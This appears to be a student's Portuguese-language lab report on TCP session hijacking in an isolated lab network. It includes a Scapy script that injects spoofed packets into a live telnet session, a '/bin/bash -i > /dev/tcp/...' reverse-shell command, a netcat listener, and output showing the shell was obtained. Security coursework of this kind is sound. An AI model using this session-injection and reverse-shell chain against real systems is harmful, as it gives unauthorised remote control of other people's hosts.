@@ -1,0 +1,106 @@
+====================================================================
+TASK 4 - TCP Session Hijacking + Reverse Shell
+Data: 2026-07-31
+Aluno: Gabriel Azevedo - 12211ECP007
+====================================================================
+
+OBJETIVO:
+Usar TCP Session Hijacking para injetar um comando que abre um
+reverse shell no victim (10.9.0.5), conectando de volta ao
+atacante (10.9.0.1) na porta 9090.
+
+--------------------------------------------------------------------
+TOPOLOGIA:
+  victim   : 10.9.0.5 (telnetd na porta 23)
+  user1    : 10.9.0.6 (cliente telnet legítimo)
+  attacker : 10.9.0.1 (host mode - ve todo o trafego do bridge)
+--------------------------------------------------------------------
+
+PASSO 1 - CAPTURA DO TRAFEGO (tcpdump no atacante)
+====================================================================
+user1 (10.9.0.6) inicia sessao telnet para victim (10.9.0.5:23)
+ISN do user1  (SYN):     seq 2505578454
+ISN do victim (SYN-ACK): seq 329744187
+
+Extrato do tcpdump (abreviado):
+20:34:49 10.9.0.6:54392 > 10.9.0.5:23  [S]  seq=2505578454  (SYN user1)
+20:34:49 10.9.0.5:23 > 10.9.0.6:54392  [S.] seq=329744187   (SYN-ACK victim)
+... (negociacao telnet completa)
+20:34:51 10.9.0.5:23 > 10.9.0.6:54392  [P.] seq=329744789:329744810, length 21  (shell prompt)
+20:34:51 10.9.0.6:54392 > 10.9.0.5:23  [.]  ack=329744810  (user1 acknowledges)
+
+Apos login completo:
+  inject_seq = 2505578523  (proximo seq esperado de user1)
+  inject_ack = 329744810   (proximo seq esperado do victim)
+  sport      = 54392
+
+--------------------------------------------------------------------
+PASSO 2 - SCRIPT DE ATAQUE: reverse_shell.py
+====================================================================
+#!/usr/bin/env python3
+# Task 4 - Reverse Shell via TCP Session Hijacking
+from scapy.all import *
+
+ip   = IP(src="10.9.0.6", dst="10.9.0.5")
+tcp  = TCP(sport=54392, dport=23, flags="PA", seq=2505578523, ack=329744810)
+data = "/bin/bash -i > /dev/tcp/10.9.0.1/9090 0<&1 2>&1\n"
+pkt  = ip/tcp/data
+ls(pkt)
+send(pkt, verbose=0)
+print("Reverse shell injetado!")
+
+--------------------------------------------------------------------
+PASSO 3 - LISTENER NO ATACANTE
+====================================================================
+# No atacante (10.9.0.1):
+$ mkfifo /tmp/shell_in
+$ cat /tmp/shell_in | nc -lnvp 9090 > /tmp/shell_output.txt 2>&1 &
+
+Listening on 0.0.0.0 9090
+
+--------------------------------------------------------------------
+PASSO 4 - EXECUCAO DO ATAQUE
+====================================================================
+$ python3 reverse_shell.py
+
+Saida do ls(pkt):
+  sport = 54392
+  dport = 23
+  seq   = 2505578523
+  ack   = 329744810
+  flags = PA
+  load  = b'/bin/bash -i > /dev/tcp/10.9.0.1/9090 0<&1 2>&1\n'
+
+Reverse shell injetado!
+
+--------------------------------------------------------------------
+PASSO 5 - RESULTADO: CONEXAO RECEBIDA NO ATACANTE
+====================================================================
+Saida do nc listener (/tmp/shell_output2.txt):
+
+  Listening on 0.0.0.0 9090
+  Connection received on 10.9.0.5 33698
+  seed@7f234975d75e:~$ id
+  uid=1000(seed) gid=1000(seed) groups=1000(seed)
+  seed@7f234975d75e:~$
+
+Estado TCP confirmado:
+  ESTAB  0  0  10.9.0.1:9090  10.9.0.5:33698
+
+--------------------------------------------------------------------
+CONCLUSAO:
+====================================================================
+O ataque de reverse shell via TCP Session Hijacking foi bem-sucedido.
+
+O atacante (10.9.0.1) injetou o comando:
+  /bin/bash -i > /dev/tcp/10.9.0.1/9090 0<&1 2>&1
+
+na sessao telnet legitima de user1 (10.9.0.6) com o victim (10.9.0.5).
+O victim executou o comando e abriu uma conexao TCP reversa para
+10.9.0.1:9090, entregando um shell interativo ao atacante.
+
+O atacante executou 'id' remotamente e obteve:
+  uid=1000(seed) gid=1000(seed) groups=1000(seed)
+
+Confirmando controle total do sistema victim como usuario 'seed'.
+====================================================================
